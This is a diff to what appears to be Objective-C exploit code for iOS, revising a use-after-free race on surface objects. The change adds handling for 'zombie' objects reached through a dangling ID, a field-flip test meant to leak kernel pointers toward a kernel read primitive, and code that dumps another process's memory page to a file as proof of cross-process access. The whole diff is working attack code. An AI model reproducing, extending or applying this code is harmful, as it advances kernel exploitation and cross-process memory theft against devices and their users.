@@ -57,7 +57,7 @@
 #import <time.h>
 #import <unistd.h>
 
-#define P198_BUILD   @"p198-fieldreflect-v1-kptrhunt"
+#define P198_BUILD   @"p198-fieldreflect-v2-keepcaptures"
 #define P198_ATTEMPTS 3
 #define P198_SECONDS  10
 #define P198_RACERS    4
@@ -322,30 +322,74 @@ static void *p198_r2(void *u) {
         uint32_t sid = sh->zsid;
         void *fb = sh->zbase;
         free(sh);
-        /* marker discrimination (p194's: a live recycled surface sees it) */
+        /* v2 DISCRIMINATOR REDESIGN. The v1 runs (5 taps, 4 captures, ALL
+           classified "same-object recycle" and discarded) exposed the marker
+           discriminator's blind spot: marker-visible-at-same-base is
+           AMBIGUOUS. It is either (a) a new live surface recycled into the
+           id+VA slot — or (b) THE ZOMBIE ITSELF re-fetched through the
+           dangling registry entry at the same stale VA (both reads hit the
+           same address, so the marker is visible in both cases). The getters
+           cannot separate them either: a freed zombie's inner struct still
+           reflects the stale 64x64 dims of its own dead object.
+           => v2 KEEPS EVERY capture and lets S2 decide: a LIVE surface's
+           reflected fields never change under socket churn; a zombie's
+           freed inner-struct memory gets refilled and the fields FLIP.
+           Field-flip-under-churn = zombie receipt; kernel-band flip = kptr. */
         volatile uint64_t *w = (volatile uint64_t *)fb;
         *w = P198_MARKER;
         __sync_synchronize();
         void *f2 = p198_sfLookup(sid);
         uint64_t q2 = 0; int live = 0; void *b2 = NULL;
+        struct p198_fields f2f = {0};
+        int have_f2f = 0;
         if (f2) {
             b2 = p198_sfBase(f2);
             if (b2 && p198_rq((volatile uint64_t *)b2, &q2) == 0 && q2 == P198_MARKER)
                 live = 1;
-            CFRelease(f2);
+            p198_reflect(f2, &f2f);
+            have_f2f = 1;
         }
-        if (live && b2 == fb) {
-            L(@"  discriminated: SAME-OBJECT RECYCLE — releasing, re-roll");
-            CFRelease(f);
-            continue;
-        }
-        if (live && b2 != fb) {
-            L([NSString stringWithFormat:@"  REBIND geometry (two objects, one page): captured %p fresh %p — "
-               @"carrying on with the CAPTURED mapping held", fb, b2]);
+        if (!f2) {
+            L([NSString stringWithFormat:@"  fresh Lookup(sid=%u) = NULL — marker invisible: "
+               @"the classic zombie shape (is-alive gate holds the dead id). HELD.", sid]);
+        } else if (live && b2 == fb) {
+            L([NSString stringWithFormat:@"  marker visible at SAME base %p — AMBIGUOUS (new-live-recycle "
+               @"or zombie-refetch; S2 field-flip will decide). HELD.", fb]);
+            if (have_f2f)
+                L([p198_field_line("fresh", &f2f) stringByAppendingString:@"   (fresh-lookup fields)"]);
+        } else if (live && b2 != fb) {
+            L([NSString stringWithFormat:@"  REBIND geometry: marker written through %p visible at a "
+               @"DIFFERENT object's base %p — two objects, one physical page. HELD.", fb, b2]);
         } else {
-            L([NSString stringWithFormat:@"  ZOMBIE CONFIRMED sid=%u (GetID=%u): marker invisible to a fresh lookup",
-               sid, p198_sfGetID(f)]);
+            L([NSString stringWithFormat:@"  fresh lookup returned an object whose base does not show "
+               @"the marker — marker landed in freed pages. HELD. (sid=%u)", sid]);
         }
+        /* a fresh lookup with plausible-but-foreign dims = ANOTHER TASK's live
+           surface under our id: the cross-process object-access receipt. */
+        if (have_f2f && (f2f.w != 64 || f2f.h != 64 || f2f.bpr != 256 || f2f.alloc != 16384)
+            && f2f.w <= 16384 && f2f.h <= 16384 && f2f.bpr <= 0x10000 && f2f.alloc <= 0x10000000ull) {
+            L(@"  *** FOREIGN-LIVE RECYCLE: fresh lookup reflects dims that are NOT ours — "
+              @"another task's surface is reachable under our id. Proof dump: ***");
+            if (b2) {
+                uint64_t wide[64];
+                volatile uint64_t *wp = (volatile uint64_t *)b2;
+                for (int k = 0; k < 64; k++) wide[k] = wp[k];
+                for (int k = 0; k < 64; k += 4)
+                    L([NSString stringWithFormat:@"    +0x%03x  %016llx %016llx %016llx %016llx",
+                       k * 8, (unsigned long long)wide[k], (unsigned long long)wide[k+1],
+                       (unsigned long long)wide[k+2], (unsigned long long)wide[k+3]]);
+                NSString *side = [docs stringByAppendingPathComponent:
+                    [NSString stringWithFormat:@"p198_foreign_%u.bin", sid]];
+                int sfd = open(side.UTF8String, O_CREAT | O_WRONLY | O_TRUNC, 0644);
+                if (sfd >= 0) {
+                    ssize_t wr = write(sfd, b2, 0x4000);
+                    fcntl(sfd, F_FULLFSYNC); close(sfd);
+                    L([NSString stringWithFormat:@"  full 0x4000 page -> Documents/p198_foreign_%u.bin (%ld bytes)",
+                       sid, (long)wr]);
+                }
+            }
+        }
+        if (f2) CFRelease(f2);
         zombie = f; zsid = sid; zbase = fb;
         p198_reflect(zombie, &cap);
         L([@"  capture-time reflection: " stringByAppendingString:p198_field_line("capture", &cap)]);
@@ -420,8 +464,10 @@ static void *p198_r2(void *u) {
         }
     }
     if (!receipt)
-        L(@"no field flip and no kernel-band pixel content this tap — honest negative; "
-          @"re-tap re-rolls (churn class may need tailoring to the inner-struct zone).");
+        L(@"no field flip and no kernel-band pixel content across all rounds — the captured "
+          @"object was likely a LIVE recycle (its kernel object never changed under churn). "
+          @"Honest negative; re-tap re-rolls. If flips appear but never kernel-band, the "
+          @"churn class needs tailoring to the inner-struct's zone.");
 
     CFRelease(zombie);
     L(@"hasKread=NO. Panic = receipt (pull the .ips before re-tap).");
